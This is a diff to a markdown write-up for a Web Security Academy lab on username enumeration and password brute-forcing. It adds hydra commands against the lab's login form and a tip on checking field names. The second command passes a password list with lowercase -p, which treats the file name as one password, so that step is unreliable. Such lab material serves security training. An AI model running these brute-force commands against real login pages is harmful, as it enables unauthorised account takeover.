@@ -15,8 +15,19 @@
 ***To solve the lab, enumerate a valid username, brute-force this user's password, then access their account page.***
     
 1. 
+    Find out the username.
     ```sh
     hydra -V -I -L usernames.txt -p meow uuid.web-security-academy.net https-post-form "/login:username=^USER^&password=meow:Invalid username" 
     ```
+
+2. 
+    Find out the password.
+    ```sh
+    hydra -V -I -l meow -p passwords.txt uuid.web-security-academy.net https-post-form "/login:username=meow&password=^PASS^:Incorrect password" 
+    ```
+
+> NOTE:
+> Using `hydra` can be tricky. *View-source* when using `hydra`. 
+> For example the method is *http* or *https*, is it *user* or *username*?
 
 </details>
